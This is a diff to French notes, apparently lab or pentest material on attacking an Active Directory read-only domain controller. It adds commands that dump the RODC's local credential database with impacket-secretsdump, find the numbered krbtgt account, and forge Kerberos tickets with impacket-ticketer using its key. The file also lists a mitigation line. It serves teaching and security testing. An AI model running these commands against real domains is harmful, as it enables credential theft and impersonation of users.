@@ -39,5 +39,7 @@ sections:
       - "**Parade** : liste « Refusés » de la réplication à jour, admins locaux du RODC restreints (LAPS), supervision du site."
   - titre: Outils
     points:
-      - "`secretsdump.py -use-vss domaine/rodc01$@IP_RODC` — base et secrets locaux."
-      - "`ntdsutil` en local, ou mimikatz `lsadump::dcsync /dc:RODC01` pour un compte précis."
+
+      - "Avec un admin local du RODC : `impacket-secretsdump -use-vss domaine.lab/administrateur:motdepasse@10.0.0.20` — base locale partielle : hash de `krbtgt_<numéro>` et des comptes cachés sur le site (`*-cached.txt` pour les mots de passe en cache)."
+      - "Le compte de clé numérotée se repère par `Get-ADUser -Filter 'sAMAccountName -like \"krbtgt_*\"'` ; son hash est dans la base extraite."
+      - "Forge : `impacket-ticketer -domain domaine.lab -domain-sid S-1-5-21-… -aesKey <clé_krbtgt_numérotée> utilisateur` — accepté pour les seuls comptes dont le mot de passe est caché sur ce RODC."
